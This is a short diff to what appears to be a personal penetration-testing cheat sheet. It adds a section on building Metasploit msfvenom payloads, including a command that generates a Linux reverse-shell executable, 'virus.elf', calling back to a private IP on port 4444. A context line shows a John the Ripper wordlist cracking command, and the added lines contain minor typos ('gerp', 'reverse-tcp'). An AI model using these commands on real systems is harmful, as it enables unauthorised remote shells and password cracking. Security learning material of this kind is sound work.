@@ -269,6 +269,18 @@ john --wordlist=/usr/share/wordlists/rockyou.txt --min-length=8 --max-length=12 
 
 
 
+## Msfvenom Payloads Making ##
+
+```bash
+msfvenom -l payloads
+```
+```bash
+msfvenom -l payloads | gerp linux
+```
+```bash
+msfvenom -p linux/x86/shell/reverse-tcp LHOST=192.168.142.128 LPORT=4444 --platform linux -a x86 -f elf -o virus.elf
+```
+
 
 
 
